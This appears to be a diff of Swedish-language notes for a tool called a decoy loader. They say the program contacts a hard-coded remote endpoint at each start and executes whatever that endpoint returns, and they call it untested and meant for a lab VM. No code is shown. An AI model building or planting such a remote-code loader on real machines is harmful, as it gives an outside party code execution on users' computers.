+- Endpointprogrammet har inte körts: inte på Windows och inte på Linux, som inte har något sätt att köra det. Inte kört: ägaren testar det i labb-VM:en.
+- Endpointprogrammets adress är fast i filen: en annan endpoint betyder ett nytt bygge. Adressen syns i filen som en UTF-16-sträng.
+- Endpointprogrammet kontakter en fjärr-endpoint och kör det endpointen svarar, varje gång det startar. Det har fortfarande ingen kommandokanal, ingen fjärråtkomst till datorn, och det skickar ingen data från datorn: förfrågan bär bara User-Agent.
+- Endpointprogrammet öppnar en anslutning när det startar, till endpointen. Program byggt utan `--endpoint` öppnar ingen.
 - Fönsterklassen heter `DecoyLoaderWindow`, och **Hjälp → Om** namnger verktyget. Båda är lätta att hitta för den som tittar.
 - Att bygga på Windows och macOS är otestat.
 - Ingen licens har valts.
